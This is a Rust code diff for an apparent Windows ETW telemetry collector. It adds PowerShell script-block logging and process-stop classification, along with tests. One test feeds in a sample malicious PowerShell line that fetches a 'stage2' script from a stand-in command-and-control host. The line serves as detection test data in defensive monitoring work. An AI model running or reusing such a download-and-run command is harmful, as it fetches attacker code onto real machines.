@@ -6,6 +6,7 @@ pub const GUID_KERNEL_REGISTRY: &str = "70eb4f03-c1de-4f73-a051-33d13d5413bd";
 pub const GUID_KERNEL_NETWORK: &str = "7dd42a49-5329-4832-8dfd-43d979153a88";
 pub const GUID_DNS_CLIENT: &str = "1c95126e-7eea-49a9-a3fe-a378b03ddb4d";
 pub const GUID_AMSI: &str = "2a576b87-09a7-520e-c21a-4942f0271d67";
+pub const GUID_POWERSHELL: &str = "a0c1853b-5c40-4b15-8766-3cf1c58f985a";
 
 fn is_baseline_system_dll(summary: &str) -> bool {
     const BASELINE_DLLS: &[&str] = &[
@@ -90,6 +91,11 @@ pub fn classify_etw_event(
         GUID_KERNEL_PROCESS => match event_id {
             // ProcessStart (1)
             1 => (EventKind::ProcessStart, summary),
+            // ProcessStop (2) emitted with non-plain prefix so VespDex start-GUID uniqueness holds
+            2 => (
+                EventKind::ProcessStart,
+                format!("process-stop: pid={pid} {summary}"),
+            ),
             // ImageLoad (5) excluding standard OS baseline CRT DLL noise
             5 if !strings.is_empty() && !is_baseline_system_dll(&summary) => {
                 (EventKind::ProcessStart, format!("image-load: {summary}"))
@@ -123,6 +129,14 @@ pub fn classify_etw_event(
             }
             _ => return None,
         },
+        GUID_POWERSHELL => match event_id {
+            // ScriptBlockLogging (4104)
+            4104 if !strings.is_empty() => (
+                EventKind::ProcessStart,
+                format!("ps-scriptblock: {summary}"),
+            ),
+            _ => return None,
+        },
         _ => return None,
     };
 
@@ -136,7 +150,7 @@ pub fn classify_etw_event(
 mod win_etw {
     use super::{
         GUID_AMSI, GUID_DNS_CLIENT, GUID_KERNEL_FILE, GUID_KERNEL_NETWORK, GUID_KERNEL_PROCESS,
-        GUID_KERNEL_REGISTRY, classify_etw_event,
+        GUID_KERNEL_REGISTRY, GUID_POWERSHELL, classify_etw_event,
     };
     use kinedex_protocol::TelemetryEvent;
     use std::collections::HashSet;
@@ -336,6 +350,7 @@ mod win_etw {
                 GUID_KERNEL_NETWORK,
                 GUID_DNS_CLIENT,
                 GUID_AMSI,
+                GUID_POWERSHELL,
             ] {
                 let guid = guid_from_str(guid_str);
                 let _ = EnableTraceEx2(
@@ -511,6 +526,21 @@ mod tests {
         .unwrap();
         assert_eq!(amsi_ev.kind, EventKind::ProcessStart);
         assert!(amsi_ev.detail.starts_with("amsi-scan:"));
+
+        let ps_ev = classify_etw_event(
+            GUID_POWERSHELL,
+            4104,
+            1234,
+            &utf16_bytes("Invoke-WebRequest http://c2.invalid/stage2.ps1"),
+        )
+        .unwrap();
+        assert_eq!(ps_ev.kind, EventKind::ProcessStart);
+        assert!(ps_ev.detail.starts_with("ps-scriptblock:"));
+
+        let stop_ev =
+            classify_etw_event(GUID_KERNEL_PROCESS, 2, 1234, &utf16_bytes("sample.exe")).unwrap();
+        assert_eq!(stop_ev.kind, EventKind::ProcessStart);
+        assert!(stop_ev.detail.starts_with("process-stop: pid=1234"));
     }
 
     #[test]
